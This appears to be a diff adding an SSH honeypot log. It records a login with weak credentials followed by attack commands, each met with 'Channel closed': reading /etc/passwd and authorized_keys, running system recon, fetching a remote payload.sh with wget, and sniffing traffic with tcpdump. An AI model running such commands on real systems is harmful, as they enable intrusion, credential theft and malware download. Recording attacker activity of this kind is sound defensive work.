@@ -1,0 +1,13 @@
+[11:02:53] ssh_auth username=deploy password=root success=True detail=Authenticated as deploy
+[11:02:54]   $ cat /etc/passwd
+[11:02:54]     Channel closed.
+[11:02:56]   $ cat /etc/issue
+[11:02:56]     Channel closed.
+[11:02:58]   $ uname -a
+[11:02:58]     Channel closed.
+[11:02:59]   $ wget http://192.168.1.1/payload.sh
+[11:02:59]     Channel closed.
+[11:03:01]   $ tcpdump -i eth0
+[11:03:01]     Channel closed.
+[11:03:02]   $ cat ~/.ssh/authorized_keys
+[11:03:02]     Channel closed.
